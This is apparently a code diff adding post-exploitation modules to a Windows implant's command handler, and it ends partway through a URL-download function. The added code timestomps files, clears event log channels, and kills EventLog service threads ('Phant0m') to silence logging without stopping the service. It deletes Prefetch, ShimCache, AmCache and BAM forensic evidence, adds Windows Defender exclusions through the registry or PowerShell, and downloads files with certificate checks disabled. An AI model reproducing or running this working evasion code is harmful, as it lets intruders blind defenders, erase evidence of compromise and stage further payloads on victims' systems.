+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    fn_NtSetInfoFile pSetInfo = ntdll ?
+        (fn_NtSetInfoFile)GetProcAddress(ntdll, "NtSetInformationFile") : NULL;
+    fn_NtQueryInfoFile pQueryInfo = ntdll ?
+        (fn_NtQueryInfoFile)GetProcAddress(ntdll, "NtQueryInformationFile") : NULL;
+
+    FILETIME ft_c, ft_a, ft_w;
+    LARGE_INTEGER li_change = {0};
+
+    SYSTEMTIME st = {0};
+    if (sscanf(ref, "%hu-%hu-%hu %hu:%hu:%hu",
+               &st.wYear, &st.wMonth, &st.wDay,
+               &st.wHour, &st.wMinute, &st.wSecond) >= 3) {
+        FILETIME ftl, ftu;
+        SystemTimeToFileTime(&st, &ftl);
+        LocalFileTimeToFileTime(&ftl, &ftu);
+        ft_c = ft_a = ft_w = ftu;
+        li_change.LowPart = ftu.dwLowDateTime;
+        li_change.HighPart = ftu.dwHighDateTime;
+        bt_emit_fmt(emit, "[*] Timestamp: %04d-%02d-%02d %02d:%02d:%02d\r\n",
+                    st.wYear, st.wMonth, st.wDay, st.wHour, st.wMinute, st.wSecond);
+    } else {
+        HANDLE hr = CreateFileA(ref, GENERIC_READ,
+                                FILE_SHARE_READ | FILE_SHARE_WRITE, NULL,
+                                OPEN_EXISTING,
+                                FILE_ATTRIBUTE_NORMAL | FILE_FLAG_BACKUP_SEMANTICS, NULL);
+        if (hr == INVALID_HANDLE_VALUE) {
+            bt_emit_fmt(emit, "[!] Cannot open reference: %s (%lu)\r\n", ref, GetLastError());
+            return;
+        }
+        GetFileTime(hr, &ft_c, &ft_a, &ft_w);
+        if (pQueryInfo) {
+            BT_IO_STATUS_BLOCK iosb = {0};
+            BT_FILE_BASIC_INFO fbi = {0};
+            if (pQueryInfo(hr, &iosb, &fbi, sizeof(fbi), BT_FileBasicInformation) == 0)
+                li_change = fbi.ChangeTime;
+        }
+        if (li_change.QuadPart == 0) {
+            li_change.LowPart = ft_w.dwLowDateTime;
+            li_change.HighPart = ft_w.dwHighDateTime;
+        }
+        CloseHandle(hr);
+        bt_emit_fmt(emit, "[*] Copying timestamps from: %s\r\n", ref);
+    }
+
+    HANDLE ht = CreateFileA(target, FILE_WRITE_ATTRIBUTES,
+                            FILE_SHARE_READ | FILE_SHARE_WRITE, NULL,
+                            OPEN_EXISTING, FILE_FLAG_BACKUP_SEMANTICS, NULL);
+    if (ht == INVALID_HANDLE_VALUE) {
+        bt_emit_fmt(emit, "[!] Cannot open target: %s (%lu)\r\n", target, GetLastError());
+        return;
+    }
+
+    if (!SetFileTime(ht, &ft_c, &ft_a, &ft_w)) {
+        bt_emit_fmt(emit, "[!] SetFileTime failed: %lu\r\n", GetLastError());
+        CloseHandle(ht);
+        return;
+    }
+
+    if (pSetInfo) {
+        BT_IO_STATUS_BLOCK iosb = {0};
+        BT_FILE_BASIC_INFO fbi = {0};
+        fbi.CreationTime.LowPart   = ft_c.dwLowDateTime;
+        fbi.CreationTime.HighPart  = ft_c.dwHighDateTime;
+        fbi.LastAccessTime.LowPart  = ft_a.dwLowDateTime;
+        fbi.LastAccessTime.HighPart = ft_a.dwHighDateTime;
+        fbi.LastWriteTime.LowPart   = ft_w.dwLowDateTime;
+        fbi.LastWriteTime.HighPart  = ft_w.dwHighDateTime;
+        fbi.ChangeTime = li_change;
+        pSetInfo(ht, &iosb, &fbi, sizeof(fbi), BT_FileBasicInformation);
+        bt_emit_str(emit, "[+] $SI ChangeTime set via NtSetInformationFile\r\n");
+    }
+
+    CloseHandle(ht);
+    bt_emit_fmt(emit, "[+] Timestamps applied to: %s\r\n", target);
+}
+
+/* ── event log manipulation ─────────────────────────────────────── */
+
+typedef struct {
+    UINT64 Value;
+    DWORD  Count;
+    DWORD  Type;
+} BT_EVT_VARIANT;
+
+static HMODULE _evt_dll(void) {
+    static HMODULE h = NULL;
+    if (!h) h = LoadLibraryA("wevtapi.dll");
+    return h;
+}
+
+static void bt_evtlog_list(bt_emit_fn emit) {
+    HMODULE wev = _evt_dll();
+    if (!wev) { bt_emit_str(emit, "[!] wevtapi.dll not available\r\n"); return; }
+
+    typedef HANDLE (WINAPI *fn_Enum)(HANDLE, DWORD);
+    typedef BOOL   (WINAPI *fn_Next)(HANDLE, DWORD, LPWSTR, PDWORD);
+    typedef HANDLE (WINAPI *fn_Open)(HANDLE, LPCWSTR, DWORD);
+    typedef BOOL   (WINAPI *fn_Info)(HANDLE, int, DWORD, void*, PDWORD);
+    typedef BOOL   (WINAPI *fn_Close)(HANDLE);
+
+    fn_Enum  pEnum  = (fn_Enum)GetProcAddress(wev, "EvtOpenChannelEnum");
+    fn_Next  pNext  = (fn_Next)GetProcAddress(wev, "EvtNextChannelPath");
+    fn_Open  pOpen  = (fn_Open)GetProcAddress(wev, "EvtOpenLog");
+    fn_Info  pInfo  = (fn_Info)GetProcAddress(wev, "EvtGetLogInfo");
+    fn_Close pClose = (fn_Close)GetProcAddress(wev, "EvtClose");
+    if (!pEnum || !pNext || !pOpen || !pInfo || !pClose) {
+        bt_emit_str(emit, "[!] Cannot resolve EVT functions\r\n");
+        return;
+    }
+
+    HANDLE hEnum = pEnum(NULL, 0);
+    if (!hEnum) { bt_emit_str(emit, "[!] EvtOpenChannelEnum failed\r\n"); return; }
+
+    bt_emit_fmt(emit, "%-60s %10s\r\n", "CHANNEL", "RECORDS");
+    bt_emit_str(emit, "------------------------------------------------------------ ----------\r\n");
+
+    WCHAR buf[512];
+    DWORD used = 0;
+    int count = 0;
+    while (pNext(hEnum, 512, buf, &used)) {
+        HANDLE hLog = pOpen(NULL, buf, 1 /* EvtOpenChannelPath */);
+        UINT64 records = 0;
+        if (hLog) {
+            BT_EVT_VARIANT var = {0};
+            DWORD vused = 0;
+            if (pInfo(hLog, 5 /* EvtLogNumberOfLogRecords */, sizeof(var), &var, &vused))
+                records = var.Value;
+            pClose(hLog);
+        }
+        if (records > 0) {
+            char narrow[512];
+            WideCharToMultiByte(CP_ACP, 0, buf, -1, narrow, sizeof(narrow), NULL, NULL);
+            bt_emit_fmt(emit, "%-60s %10llu\r\n", narrow, (unsigned long long)records);
+            count++;
+        }
+        used = 0;
+    }
+    pClose(hEnum);
+    bt_emit_fmt(emit, "\r\n[+] %d channels with records\r\n", count);
+}
+
+static void bt_evtlog_clear(bt_emit_fn emit, const char *channel) {
+    HMODULE wev = _evt_dll();
+    if (!wev) { bt_emit_str(emit, "[!] wevtapi.dll not available\r\n"); return; }
+
+    typedef BOOL (WINAPI *fn_Clear)(HANDLE, LPCWSTR, LPCWSTR, DWORD);
+    fn_Clear pClear = (fn_Clear)GetProcAddress(wev, "EvtClearLog");
+    if (!pClear) { bt_emit_str(emit, "[!] EvtClearLog not found\r\n"); return; }
+
+    WCHAR wch[256];
+    MultiByteToWideChar(CP_ACP, 0, channel, -1, wch, 256);
+
+    if (pClear(NULL, wch, NULL, 0))
+        bt_emit_fmt(emit, "[+] Cleared: %s\r\n", channel);
+    else
+        bt_emit_fmt(emit, "[!] Failed to clear %s: %lu\r\n", channel, GetLastError());
+}
+
+#define BT_ThreadQuerySetWin32StartAddress 9
+
+static void bt_evtlog_threadkill(bt_emit_fn emit) {
+    bt_emit_str(emit, "[*] Phant0m: killing EventLog service threads...\r\n");
+    enable_privilege("SeDebugPrivilege");
+
+    SC_HANDLE scm = OpenSCManagerA(NULL, NULL, SC_MANAGER_CONNECT);
+    if (!scm) { bt_emit_fmt(emit, "[!] OpenSCManager: %lu\r\n", GetLastError()); return; }
+
+    SC_HANDLE svc = OpenServiceA(scm, "EventLog", SERVICE_QUERY_STATUS);
+    if (!svc) {
+        bt_emit_fmt(emit, "[!] OpenService(EventLog): %lu\r\n", GetLastError());
+        CloseServiceHandle(scm);
+        return;
+    }
+
+    SERVICE_STATUS_PROCESS ssp;
+    DWORD needed;
+    if (!QueryServiceStatusEx(svc, SC_STATUS_PROCESS_INFO,
+                              (LPBYTE)&ssp, sizeof(ssp), &needed)) {
+        bt_emit_fmt(emit, "[!] QueryServiceStatusEx: %lu\r\n", GetLastError());
+        CloseServiceHandle(svc); CloseServiceHandle(scm);
+        return;
+    }
+    DWORD evt_pid = ssp.dwProcessId;
+    CloseServiceHandle(svc);
+    CloseServiceHandle(scm);
+
+    if (!evt_pid) { bt_emit_str(emit, "[!] EventLog PID is 0\r\n"); return; }
+    bt_emit_fmt(emit, "[*] EventLog service PID: %lu\r\n", evt_pid);
+
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE | TH32CS_SNAPMODULE32, evt_pid);
+    if (snap == INVALID_HANDLE_VALUE) {
+        bt_emit_fmt(emit, "[!] Module snapshot failed: %lu (need SeDebugPrivilege)\r\n", GetLastError());
+        return;
+    }
+
+    MODULEENTRY32 me = { .dwSize = sizeof(me) };
+    ULONG_PTR wev_base = 0, wev_end = 0;
+    if (Module32First(snap, &me)) {
+        do {
+            if (_stricmp(me.szModule, "wevtsvc.dll") == 0) {
+                wev_base = (ULONG_PTR)me.modBaseAddr;
+                wev_end = wev_base + me.modBaseSize;
+                break;
+            }
+        } while (Module32Next(snap, &me));
+    }
+    CloseHandle(snap);
+
+    if (!wev_base) {
+        bt_emit_str(emit, "[!] wevtsvc.dll not found in EventLog process\r\n");
+        return;
+    }
+    bt_emit_fmt(emit, "[*] wevtsvc.dll: 0x%llx - 0x%llx\r\n",
+                (unsigned long long)wev_base, (unsigned long long)wev_end);
+
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    typedef LONG (NTAPI *fn_NtQIT)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+    fn_NtQIT pNtQIT = ntdll ?
+        (fn_NtQIT)GetProcAddress(ntdll, "NtQueryInformationThread") : NULL;
+    if (!pNtQIT) {
+        bt_emit_str(emit, "[!] NtQueryInformationThread not found\r\n");
+        return;
+    }
+
+    HANDLE tsnap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (tsnap == INVALID_HANDLE_VALUE) {
+        bt_emit_str(emit, "[!] Thread snapshot failed\r\n");
+        return;
+    }
+
+    THREADENTRY32 te = { .dwSize = sizeof(te) };
+    int killed = 0;
+    if (Thread32First(tsnap, &te)) {
+        do {
+            if (te.th32OwnerProcessID != evt_pid) continue;
+            HANDLE hThread = OpenThread(THREAD_QUERY_INFORMATION | THREAD_TERMINATE,
+                                        FALSE, te.th32ThreadID);
+            if (!hThread) continue;
+
+            PVOID start_addr = NULL;
+            ULONG retlen = 0;
+            if (pNtQIT(hThread, BT_ThreadQuerySetWin32StartAddress,
+                       &start_addr, sizeof(start_addr), &retlen) == 0) {
+                ULONG_PTR addr = (ULONG_PTR)start_addr;
+                if (addr >= wev_base && addr < wev_end) {
+                    if (TerminateThread(hThread, 0)) {
+                        bt_emit_fmt(emit, "[+] Killed TID %lu (start=0x%llx)\r\n",
+                                    te.th32ThreadID, (unsigned long long)addr);
+                        killed++;
+                    }
+                }
+            }
+            CloseHandle(hThread);
+        } while (Thread32Next(tsnap, &te));
+    }
+    CloseHandle(tsnap);
+
+    bt_emit_fmt(emit, "[+] Killed %d EventLog thread%s\r\n", killed, killed == 1 ? "" : "s");
+    if (killed > 0)
+        bt_emit_str(emit, "[*] Event logging disabled (service still appears running)\r\n");
+}
+
+static void bt_evtlog(bt_emit_fn emit, const char *args) {
+    if (!args || !*args) {
+        bt_emit_str(emit,
+            "Usage: !evtlog <action> [args]\r\n"
+            "  !evtlog list               List channels with records\r\n"
+            "  !evtlog clear <channel>    Clear entire channel\r\n"
+            "  !evtlog threadkill         Kill EventLog threads (Phant0m)\r\n");
+        return;
+    }
+    if (starts(args, "list"))           bt_evtlog_list(emit);
+    else if (starts(args, "clear "))    bt_evtlog_clear(emit, skip_ws(args + 6));
+    else if (starts(args, "threadkill")) bt_evtlog_threadkill(emit);
+    else bt_emit_fmt(emit, "[!] Unknown evtlog action: %s\r\n", args);
+}
+
+/* ── forensic artifact cleanup ──────────────────────────────────── */
+
+static void bt_forensic_prefetch(bt_emit_fn emit, const char *name) {
+    bt_emit_str(emit, "[*] Cleaning prefetch files...\r\n");
+    enable_privilege("SeBackupPrivilege");
+
+    WIN32_FIND_DATAA fd;
+    HANDLE hf = FindFirstFileA("C:\\Windows\\Prefetch\\*.pf", &fd);
+    if (hf == INVALID_HANDLE_VALUE) {
+        bt_emit_str(emit, "[*] No prefetch files found (or access denied)\r\n");
+        return;
+    }
+
+    int deleted = 0;
+    do {
+        if (name && !bt_icontains(fd.cFileName, name)) continue;
+        char path[MAX_PATH];
+        snprintf(path, sizeof(path), "C:\\Windows\\Prefetch\\%s", fd.cFileName);
+        if (DeleteFileA(path)) {
+            bt_emit_fmt(emit, "    [-] %s\r\n", fd.cFileName);
+            deleted++;
+        }
+    } while (FindNextFileA(hf, &fd));
+    FindClose(hf);
+
+    bt_emit_fmt(emit, "[+] Deleted %d prefetch file%s\r\n", deleted, deleted == 1 ? "" : "s");
+}
+
+static void bt_forensic_shimcache(bt_emit_fn emit, const char *name) {
+    bt_emit_str(emit, "[*] Cleaning AppCompatCache (ShimCache)...\r\n");
+    enable_privilege("SeBackupPrivilege");
+    enable_privilege("SeRestorePrivilege");
+
+    HKEY hk;
+    LONG rc = RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+        "SYSTEM\\CurrentControlSet\\Control\\Session Manager\\AppCompatCache",
+        0, KEY_ALL_ACCESS, &hk);
+    if (rc != ERROR_SUCCESS) {
+        bt_emit_fmt(emit, "[!] Cannot open AppCompatCache: %ld\r\n", rc);
+        return;
+    }
+
+    if (name) {
+        DWORD data_len = 0;
+        RegQueryValueExA(hk, "AppCompatCache", NULL, NULL, NULL, &data_len);
+        if (data_len > 0) {
+            BYTE *data = (BYTE *)malloc(data_len);
+            if (data) {
+                RegQueryValueExA(hk, "AppCompatCache", NULL, NULL, data, &data_len);
+                WCHAR wname[256];
+                int wlen = MultiByteToWideChar(CP_ACP, 0, name, -1, wname, 256);
+                BOOL found = FALSE;
+                int search_chars = wlen - 1;
+                for (DWORD i = 0; i + search_chars * 2 <= data_len; i += 2) {
+                    if (_wcsnicmp((WCHAR *)(data + i), wname, search_chars) == 0) {
+                        found = TRUE;
+                        break;
+                    }
+                }
+                free(data);
+                if (!found) {
+                    bt_emit_fmt(emit, "[*] '%s' not found in ShimCache\r\n", name);
+                    RegCloseKey(hk);
+                    return;
+                }
+            }
+        }
+        bt_emit_fmt(emit, "[*] Found '%s' in ShimCache, wiping cache\r\n", name);
+    }
+
+    rc = RegDeleteValueA(hk, "AppCompatCache");
+    RegCloseKey(hk);
+    if (rc == ERROR_SUCCESS)
+        bt_emit_str(emit, "[+] AppCompatCache wiped (regenerates on reboot)\r\n");
+    else
+        bt_emit_fmt(emit, "[!] Failed to wipe AppCompatCache: %ld\r\n", rc);
+}
+
+static void bt_forensic_amcache(bt_emit_fn emit, const char *name) {
+    bt_emit_str(emit, "[*] Cleaning AmCache...\r\n");
+    enable_privilege("SeBackupPrivilege");
+    enable_privilege("SeRestorePrivilege");
+
+    LONG rc = RegLoadKeyA(HKEY_LOCAL_MACHINE, "BT_AMCACHE_TEMP",
+                          "C:\\Windows\\appcompat\\Programs\\Amcache.hve");
+    if (rc != ERROR_SUCCESS) {
+        bt_emit_fmt(emit, "[!] Cannot load Amcache.hve: %ld\r\n", rc);
+        bt_emit_str(emit, "[*] Hive is likely locked — try: sc stop PcaSvc, then retry\r\n");
+        return;
+    }
+
+    HKEY hroot;
+    int removed = 0;
+    rc = RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+        "BT_AMCACHE_TEMP\\Root\\InventoryApplicationFile",
+        0, KEY_READ | KEY_ENUMERATE_SUB_KEYS, &hroot);
+    if (rc == ERROR_SUCCESS) {
+        char subkey[512];
+        DWORD idx = 0, slen = sizeof(subkey);
+        char *to_delete[1024];
+        int del_count = 0;
+
+        while (RegEnumKeyExA(hroot, idx++, subkey, &slen,
+                             NULL, NULL, NULL, NULL) == ERROR_SUCCESS) {
+            if (!name || bt_icontains(subkey, name)) {
+                if (del_count < 1024) to_delete[del_count++] = _strdup(subkey);
+            }
+            slen = sizeof(subkey);
+        }
+        RegCloseKey(hroot);
+
+        if (del_count > 0) {
+            rc = RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+                "BT_AMCACHE_TEMP\\Root\\InventoryApplicationFile",
+                0, KEY_ALL_ACCESS, &hroot);
+            if (rc == ERROR_SUCCESS) {
+                for (int i = 0; i < del_count; i++) {
+                    if (RegDeleteKeyA(hroot, to_delete[i]) == ERROR_SUCCESS) {
+                        bt_emit_fmt(emit, "    [-] %s\r\n", to_delete[i]);
+                        removed++;
+                    }
+                    free(to_delete[i]);
+                }
+                RegCloseKey(hroot);
+            } else {
+                for (int i = 0; i < del_count; i++) free(to_delete[i]);
+            }
+        }
+    }
+
+    RegUnLoadKeyA(HKEY_LOCAL_MACHINE, "BT_AMCACHE_TEMP");
+    bt_emit_fmt(emit, "[+] Removed %d AmCache entr%s\r\n",
+                removed, removed == 1 ? "y" : "ies");
+}
+
+static void bt_forensic_bam(bt_emit_fn emit, const char *name) {
+    bt_emit_str(emit, "[*] Cleaning BAM (Background Activity Moderator)...\r\n");
+    enable_privilege("SeBackupPrivilege");
+    enable_privilege("SeRestorePrivilege");
+
+    HKEY hbam;
+    LONG rc = RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+        "SYSTEM\\CurrentControlSet\\Services\\bam\\State\\UserSettings",
+        0, KEY_READ | KEY_ENUMERATE_SUB_KEYS, &hbam);
+    if (rc != ERROR_SUCCESS) {
+        rc = RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SYSTEM\\CurrentControlSet\\Services\\bam\\UserSettings",
+            0, KEY_READ | KEY_ENUMERATE_SUB_KEYS, &hbam);
+    }
+    if (rc != ERROR_SUCCESS) {
+        bt_emit_fmt(emit, "[!] BAM key not found: %ld (may not exist on this OS)\r\n", rc);
+        return;
+    }
+
+    char sid_key[256];
+    DWORD sidx = 0, klen = sizeof(sid_key);
+    int total_removed = 0;
+
+    while (RegEnumKeyExA(hbam, sidx++, sid_key, &klen,
+                         NULL, NULL, NULL, NULL) == ERROR_SUCCESS) {
+        HKEY huser;
+        if (RegOpenKeyExA(hbam, sid_key, 0, KEY_ALL_ACCESS, &huser) == ERROR_SUCCESS) {
+            char val_name[MAX_PATH];
+            DWORD vi = 0, vlen = sizeof(val_name);
+            char *to_delete[512];
+            int del_count = 0;
+
+            while (RegEnumValueA(huser, vi++, val_name, &vlen,
+                                 NULL, NULL, NULL, NULL) == ERROR_SUCCESS) {
+                if (_stricmp(val_name, "Version") == 0 ||
+                    _stricmp(val_name, "SequenceNumber") == 0) {
+                    vlen = sizeof(val_name);
+                    continue;
+                }
+                if (!name || bt_icontains(val_name, name)) {
+                    if (del_count < 512) to_delete[del_count++] = _strdup(val_name);
+                }
+                vlen = sizeof(val_name);
+            }
+
+            for (int i = 0; i < del_count; i++) {
+                if (RegDeleteValueA(huser, to_delete[i]) == ERROR_SUCCESS) {
+                    bt_emit_fmt(emit, "    [-] %s\\%s\r\n", sid_key, to_delete[i]);
+                    total_removed++;
+                }
+                free(to_delete[i]);
+            }
+            RegCloseKey(huser);
+        }
+        klen = sizeof(sid_key);
+    }
+    RegCloseKey(hbam);
+
+    bt_emit_fmt(emit, "[+] Removed %d BAM entr%s\r\n",
+                total_removed, total_removed == 1 ? "y" : "ies");
+}
+
+static void bt_forensic(bt_emit_fn emit, const char *args) {
+    if (!args || !*args) {
+        bt_emit_str(emit,
+            "Usage: !forensic <action> [name]\r\n"
+            "  !forensic prefetch [name]    Delete prefetch files\r\n"
+            "  !forensic shimcache [name]   Wipe ShimCache (or verify match first)\r\n"
+            "  !forensic amcache [name]     Clean AmCache entries\r\n"
+            "  !forensic bam [name]         Clean BAM entries\r\n"
+            "  !forensic all [name]         Clean all forensic artifacts\r\n"
+            "  [name] filters to matching entries. Omit to clean all.\r\n");
+        return;
+    }
+
+    char action[32] = {0};
+    sscanf(args, "%31s", action);
+    const char *rest = skip_ws(args + strlen(action));
+    const char *name = rest[0] ? rest : NULL;
+
+    if (_stricmp(action, "prefetch") == 0) {
+        bt_forensic_prefetch(emit, name);
+    } else if (_stricmp(action, "shimcache") == 0) {
+        bt_forensic_shimcache(emit, name);
+    } else if (_stricmp(action, "amcache") == 0) {
+        bt_forensic_amcache(emit, name);
+    } else if (_stricmp(action, "bam") == 0) {
+        bt_forensic_bam(emit, name);
+    } else if (_stricmp(action, "all") == 0) {
+        bt_forensic_prefetch(emit, name);
+        bt_forensic_shimcache(emit, name);
+        bt_forensic_amcache(emit, name);
+        bt_forensic_bam(emit, name);
+    } else {
+        bt_emit_fmt(emit, "[!] Unknown forensic action: %s\r\n", action);
+    }
+}
+
+/* ── Defender exclusion management ──────────────────────────────── */
+
+static void bt_defender(bt_emit_fn emit, const char *args) {
+    if (!args || !args[0]) {
+        bt_emit_str(emit,
+            "Usage:\r\n"
+            "  !defender add_excl <path|process|ext>\r\n"
+            "  !defender del_excl <path|process|ext>\r\n"
+            "  !defender status\r\n");
+        return;
+    }
+
+    if (starts(args, "status")) {
+        HKEY hKey;
+        LONG r = RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SOFTWARE\\Microsoft\\Windows Defender\\Features", 0, KEY_READ, &hKey);
+        if (r == ERROR_SUCCESS) {
+            DWORD tp = 0, sz = sizeof(tp);
+            RegQueryValueExA(hKey, "TamperProtection", NULL, NULL, (BYTE *)&tp, &sz);
+            RegCloseKey(hKey);
+            bt_emit_fmt(emit, "[*] Tamper Protection: %s\r\n", tp ? "ENABLED" : "DISABLED");
+        } else {
+            bt_emit_str(emit, "[*] Cannot read Defender status (access denied or not installed)\r\n");
+        }
+
+        r = RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+            "SOFTWARE\\Microsoft\\Windows Defender\\Real-Time Protection", 0, KEY_READ, &hKey);
+        if (r == ERROR_SUCCESS) {
+            DWORD rtp = 0, sz = sizeof(rtp);
+            RegQueryValueExA(hKey, "DisableRealtimeMonitoring", NULL, NULL, (BYTE *)&rtp, &sz);
+            RegCloseKey(hKey);
+            bt_emit_fmt(emit, "[*] Real-Time Protection: %s\r\n", rtp ? "DISABLED" : "ENABLED");
+        }
+
+        const char *excl_keys[] = { "Paths", "Processes", "Extensions" };
+        for (int i = 0; i < 3; i++) {
+            char subkey[256];
+            snprintf(subkey, sizeof(subkey),
+                "SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\%s", excl_keys[i]);
+            r = RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_READ, &hKey);
+            if (r == ERROR_SUCCESS) {
+                char name[MAX_PATH];
+                DWORD idx = 0, nlen = MAX_PATH;
+                bt_emit_fmt(emit, "[*] %s exclusions:\r\n", excl_keys[i]);
+                while (RegEnumValueA(hKey, idx++, name, &nlen, NULL, NULL, NULL, NULL) == ERROR_SUCCESS) {
+                    bt_emit_fmt(emit, "    %s\r\n", name);
+                    nlen = MAX_PATH;
+                }
+                RegCloseKey(hKey);
+            }
+        }
+        return;
+    }
+
+    int is_add = starts(args, "add_excl ");
+    int is_del = starts(args, "del_excl ");
+    if (!is_add && !is_del) {
+        bt_emit_str(emit, "[!] Usage: !defender add_excl|del_excl <value>\r\n");
+        return;
+    }
+
+    const char *val = skip_ws(args + 9);
+    if (!val[0]) {
+        bt_emit_str(emit, "[!] No value specified\r\n");
+        return;
+    }
+
+    const char *type = "Paths";
+    if (strchr(val, '.') && !strchr(val, '\\') && !strchr(val, '/') && strlen(val) < 10) {
+        type = "Extensions";
+    } else if (!strchr(val, '\\') && !strchr(val, '/')) {
+        type = "Processes";
+    }
+
+    char subkey[256];
+    snprintf(subkey, sizeof(subkey),
+        "SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\%s", type);
+
+    if (is_add) {
+        HKEY hKey;
+        LONG r = RegCreateKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, NULL,
+            REG_OPTION_NON_VOLATILE, KEY_WRITE, NULL, &hKey, NULL);
+        if (r != ERROR_SUCCESS) {
+            char pscmd[1024];
+            if (strcmp(type, "Paths") == 0)
+                snprintf(pscmd, sizeof(pscmd),
+                    "powershell -c \"Set-MpPreference -ExclusionPath '%s'\" 2>nul", val);
+            else if (strcmp(type, "Processes") == 0)
+                snprintf(pscmd, sizeof(pscmd),
+                    "powershell -c \"Set-MpPreference -ExclusionProcess '%s'\" 2>nul", val);
+            else
+                snprintf(pscmd, sizeof(pscmd),
+                    "powershell -c \"Set-MpPreference -ExclusionExtension '%s'\" 2>nul", val);
+            system(pscmd);
+            bt_emit_fmt(emit, "[*] PowerShell fallback for %s exclusion: %s\r\n", type, val);
+            return;
+        }
+        DWORD zero = 0;
+        RegSetValueExA(hKey, val, 0, REG_DWORD, (BYTE *)&zero, sizeof(zero));
+        RegCloseKey(hKey);
+        bt_emit_fmt(emit, "[+] Added %s exclusion: %s\r\n", type, val);
+    } else {
+        HKEY hKey;
+        LONG r = RegOpenKeyExA(HKEY_LOCAL_MACHINE, subkey, 0, KEY_WRITE, &hKey);
+        if (r == ERROR_SUCCESS) {
+            RegDeleteValueA(hKey, val);
+            RegCloseKey(hKey);
+            bt_emit_fmt(emit, "[+] Removed %s exclusion: %s\r\n", type, val);
+        } else {
+            bt_emit_fmt(emit, "[!] Cannot open exclusion key (rc=%ld)\r\n", r);
+        }
+    }
+}
+
+
+
+/* ── fetch (download URL to local disk) ─────────────────────────── */
+
+static void bt_fetch(bt_emit_fn emit, const char *args) {
+    if (!args || !args[0]) {
+        bt_emit_str(emit, "[!] Usage: !fetch <url> [dest_path]\r\n");
+        return;
+    }
+
+    /* split into url and optional dest */
+    char url[2048] = {0};
+    char dest[MAX_PATH] = {0};
+    const char *sp = strchr(args, ' ');
+    if (sp) {
+        size_t ulen = (size_t)(sp - args);
+        if (ulen >= sizeof(url)) ulen = sizeof(url) - 1;
+        memcpy(url, args, ulen);
+        url[ulen] = '\0';
+        strncpy(dest, skip_ws(sp + 1), MAX_PATH - 1);
+    } else {
+        strncpy(url, args, sizeof(url) - 1);
+    }
+
+    /* crack the URL */
+    URL_COMPONENTSW uc;
+    memset(&uc, 0, sizeof(uc));
+    uc.dwStructSize = sizeof(uc);
+    wchar_t whost[512] = {0}, wpath[2048] = {0};
+    uc.lpszHostName   = whost; uc.dwHostNameLength   = 512;
+    uc.lpszUrlPath    = wpath; uc.dwUrlPathLength    = 2048;
+
+    wchar_t wurl[2048];
+    MultiByteToWideChar(CP_ACP, 0, url, -1, wurl, 2048);
+    if (!WinHttpCrackUrl(wurl, 0, 0, &uc)) {
+        bt_emit_str(emit, "[!] Invalid URL\r\n");
+        return;
+    }
+    BOOL is_https = (uc.nScheme == INTERNET_SCHEME_HTTPS);
+
+    /* derive dest path from URL filename if not specified */
+    if (!dest[0]) {
+        /* find last '/' or '\\' in path */
+        wchar_t *sl = wcsrchr(wpath, L'/');
+        if (!sl) sl = wcsrchr(wpath, L'\\');
+        const wchar_t *wname = sl ? sl + 1 : wpath;
+        /* strip query string */
+        wchar_t wfname[MAX_PATH] = {0};
+        wcsncpy(wfname, wname, MAX_PATH - 1);
+        wchar_t *q = wcschr(wfname, L'?');
+        if (q) *q = L'\0';
+        if (!wfname[0]) wcscpy(wfname, L"download.bin");
+
+        char tmpdir[MAX_PATH];
+        GetTempPathA(MAX_PATH, tmpdir);
+        char fname[MAX_PATH];
+        WideCharToMultiByte(CP_ACP, 0, wfname, -1, fname, MAX_PATH, NULL, NULL);
+        snprintf(dest, MAX_PATH, "%s%s", tmpdir, fname);
+    }
+
+    /* open WinHTTP session */
+    HINTERNET hSess = WinHttpOpen(
+        L"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+        WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSess) { bt_emit_str(emit, "[!] WinHttpOpen failed\r\n"); return; }
+
+    HINTERNET hConn = WinHttpConnect(hSess, whost, uc.nPort, 0);
+    if (!hConn) {
+        WinHttpCloseHandle(hSess);
+        bt_emit_str(emit, "[!] WinHttpConnect failed\r\n"); return;
+    }
+
+    DWORD flags = is_https ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET hReq = WinHttpOpenRequest(hConn, L"GET", wpath,
+        NULL, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    if (!hReq) {
+        WinHttpCloseHandle(hConn); WinHttpCloseHandle(hSess);
+        bt_emit_str(emit, "[!] WinHttpOpenRequest failed\r\n"); return;
+    }
+    if (is_https) {
+        DWORD opt = SECURITY_FLAG_IGNORE_UNKNOWN_CA |
+                    SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
+                    SECURITY_FLAG_IGNORE_CERT_CN_INVALID;
+        WinHttpSetOption(hReq, WINHTTP_OPTION_SECURITY_FLAGS, &opt, sizeof(opt));
+    }
+
+    /* follow redirects automatically (default), send request */
+    if (!WinHttpSendRequest(hReq, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                            WINHTTP_NO_REQUEST_DATA, 0, 0, 0) ||
+        !WinHttpReceiveResponse(hReq, NULL)) {
+        WinHttpCloseHandle(hReq); WinHttpCloseHandle(hConn); WinHttpCloseHandle(hSess);
+        bt_emit_str(emit, "[!] HTTP request failed\r\n"); return;
+    }
+
+    /* check status code */
+    DWORD status = 0, status_sz = sizeof(status);
+    WinHttpQueryHeaders(hReq,
+        WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
